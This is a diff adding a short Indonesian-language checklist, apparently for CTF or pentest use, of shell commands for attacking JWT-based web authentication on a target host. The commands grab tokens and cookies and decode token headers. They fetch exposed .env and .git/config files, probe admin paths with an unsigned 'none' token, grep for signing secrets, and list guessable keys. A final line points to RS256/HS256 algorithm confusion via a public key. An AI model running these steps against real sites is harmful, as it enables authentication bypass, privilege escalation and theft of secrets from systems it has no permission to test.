@@ -1,0 +1,13 @@
+# Dork (≤25 baris)
+- `curl -s -D- -o /dev/null "$H/" | grep -i '^authorization\|^set-cookie'`
+- `curl -s -X POST $H/login -H 'content-type: application/json' -d '{"user":"a","pass":"a"}' | jq -r .token`
+- `cut -d. -f1 /tmp/user.tok | base64 -d 2>/dev/null; echo` — lihat `alg` + `kid`
+- `curl -s $H/health $H/.well-known/jwks.json $H/api/health`
+- `curl -s -o /dev/null -w '%{http_code}\n' -H "Authorization: Bearer x.y.z" $H/me`
+- `grep -rIl 'jsonwebtoken\|jwt.sign\|jwt.verify\|JWT_SECRET' . --include=*.js --include=*.ts --include=.env*`
+- `curl -s $H/main.js $H/app.js $H/js/app.js | grep -n 'secret\|algorithms\|decode'`
+- `curl -s "$H/.git/config" | head -3` ; `curl -s "$H/.env"`
+- `for p in admin panel dashboard internal api/admin; do echo -n "$p "; curl -s -o /dev/null -w '%{http_code}\n' $H/$p -H "Authorization: Bearer $(cat /tmp/none.tok)"; done`
+- `echo '{"role":"admin"}' | jq -c . >/dev/null && python3 -c "import json;print(json.load(open('/tmp/user.tok')))"` — pola klaim
+- sumber kunci: nama repo/app, nama perusahaan, `secret+123`, `jwt+secret`, `changeme`, `dev2024`
+- cek juga `alg:"RS256"` + endpoint yang menerbitkan `public.pem` (jalur confusion)
